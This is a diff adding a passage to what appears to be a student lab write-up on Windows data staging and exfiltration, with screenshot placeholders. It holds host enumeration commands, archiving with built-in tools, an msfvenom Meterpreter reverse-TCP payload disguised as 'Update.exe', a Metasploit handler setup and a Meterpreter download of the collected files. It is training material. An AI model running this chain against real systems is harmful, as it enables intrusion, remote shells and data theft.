@@ -146,6 +146,243 @@ then run:
 <img width="949" height="219" alt="image" src="https://github.com/user-attachments/assets/0b271a1d-41b7-4624-8475-f6abae661169" />
 
 
+
+
+
+# Data Staging and Exfiltration
+
+## Prerequisites
+
+1. Install **7-Zip**.
+2. Verify the other compression tools are available:
+
+```powershell
+tar --version
+makecab /?
+diantz /?
+Get-Command Compress-Archive
+```
+
+---
+
+# Task 1: Enumeration and Compression
+
+## System Enumeration
+
+I created `C:\temp` and used a PowerShell script to collect system information into individual text files.
+
+```powershell
+New-Item -ItemType Directory -Path C:\temp -Force
+
+whoami /all > C:\temp\01_user_groups_privileges.txt 2>&1
+tasklist > C:\temp\02_running_processes.txt 2>&1
+netstat -ano > C:\temp\03_network_connections.txt 2>&1
+sc.exe query > C:\temp\04_running_services.txt 2>&1
+net.exe user > C:\temp\05_local_users.txt 2>&1
+net.exe localgroup > C:\temp\06_local_groups.txt 2>&1
+net.exe localgroup Administrators > C:\temp\07_administrators.txt 2>&1
+ipconfig /all > C:\temp\08_network_configuration.txt 2>&1
+netsh advfirewall show allprofiles > C:\temp\09_firewall_policies.txt 2>&1
+arp -a > C:\temp\10_arp_table.txt 2>&1
+net.exe session > C:\temp\11_smb_sessions.txt 2>&1
+systeminfo > C:\temp\12_system_information.txt 2>&1
+```
+
+**Screenshot:**  
+[INSERT ENUMERATION SCRIPT/OUTPUT SCREENSHOT HERE]
+
+---
+
+## Additional LOLBins
+
+Five additional usable LOLBins were also identified and tested.
+
+**Screenshot:**  
+[INSERT LOLBIN SCREENSHOT HERE]
+
+---
+
+## Archive Directory
+
+I created a directory to store the compressed enumeration files.
+
+```powershell
+New-Item -ItemType Directory -Path C:\archives -Force
+```
+
+---
+
+## PowerShell ZIP
+
+The enumeration files were compressed using PowerShell's `Compress-Archive`.
+
+```powershell
+Compress-Archive -Path C:\temp\*.txt `
+-DestinationPath C:\archives\enumeration-powershell.zip `
+-Force
+```
+
+The archive was verified with:
+
+```powershell
+Get-Item C:\archives\enumeration-powershell.zip
+```
+
+**Screenshot:**  
+[INSERT POWERSHELL ZIP SCREENSHOT HERE]
+
+**Verification Screenshot:**  
+[INSERT POWERSHELL ZIP VERIFICATION SCREENSHOT HERE]
+
+---
+
+## TAR.GZ
+
+The enumeration files were compressed into a `.tar.gz` archive.
+
+```powershell
+tar -czf C:\archives\enumeration-tar.tar.gz -C C:\temp .
+```
+
+The archive was verified with:
+
+```powershell
+Get-Item C:\archives\enumeration-tar.tar.gz
+```
+
+**Screenshot:**  
+[INSERT TAR.GZ VERIFICATION SCREENSHOT HERE]
+
+---
+
+## 7-Zip
+
+The files were compressed using 7-Zip.
+
+```powershell
+& "C:\Tools\7zip\7zr.exe" a C:\archives\enumeration-7zip.7z C:\temp\*.txt
+```
+
+**Screenshot:**  
+[INSERT 7-ZIP SCREENSHOT HERE]
+
+---
+
+## MakeCab
+
+I created a PowerShell script that generated a `.ddf` file for `makecab`.
+
+```powershell
+$ddf = @(
+'.OPTION EXPLICIT'
+'.Set CabinetNameTemplate=enumeration-makecab.cab'
+'.Set DiskDirectoryTemplate=C:\archives'
+'.Set CompressionType=MSZIP'
+'.Set Cabinet=on'
+'.Set Compress=on'
+)
+
+$ddf += Get-ChildItem C:\temp\*.txt | ForEach-Object { $_.FullName }
+
+$ddf | Set-Content C:\archives\makecab.ddf
+
+makecab /F C:\archives\makecab.ddf
+```
+
+The archive was verified using:
+
+```powershell
+Get-Item C:\archives\enumeration-makecab.cab
+```
+
+**Screenshot:**  
+[INSERT MAKECAB SCREENSHOT HERE]
+
+---
+
+## Final Archive Verification
+
+After creating the archives, I displayed everything inside `C:\archives`.
+
+```powershell
+Get-ChildItem C:\archives
+```
+
+**Screenshot:**  
+[INSERT FINAL ARCHIVE DIRECTORY SCREENSHOT HERE]
+
+---
+
+# Task 2: File Transfer and Meterpreter
+
+## Payload Creation
+
+On the Kali VM, I created the Windows payload.
+
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=4444 -f exe > Update.exe
+```
+
+---
+
+## Metasploit Handler
+
+I launched Metasploit.
+
+```bash
+msfconsole
+```
+
+Then configured the multi-handler.
+
+```text
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST <KALI_IP>
+set LPORT 4444
+run
+```
+
+---
+
+## Python Web Server
+
+I started a Python web server on Kali so the file could be accessed from the Windows VM.
+
+```bash
+python3 -m http.server 80
+```
+
+**Screenshot:**  
+[INSERT PYTHON WEB SERVER SCREENSHOT HERE]
+
+---
+
+## Meterpreter Connection
+
+After completing the required lab security configuration, the payload was executed and a Meterpreter session connected back to Kali.
+
+**Screenshot:**  
+[INSERT METERPRETER CONNECTION SCREENSHOT HERE]
+
+---
+
+## Download Enumeration Files
+
+From the Meterpreter session, I downloaded the enumeration directory.
+
+```text
+download c:\temp
+```
+
+**Screenshots:**  
+[INSERT DOWNLOAD SCREENSHOT 1 HERE]
+
+[INSERT DOWNLOAD SCREENSHOT 2 HERE]
+
+---
+
+
 # Task 3: Archive Decompression and Verification
 
 ## 7-Zip Archive
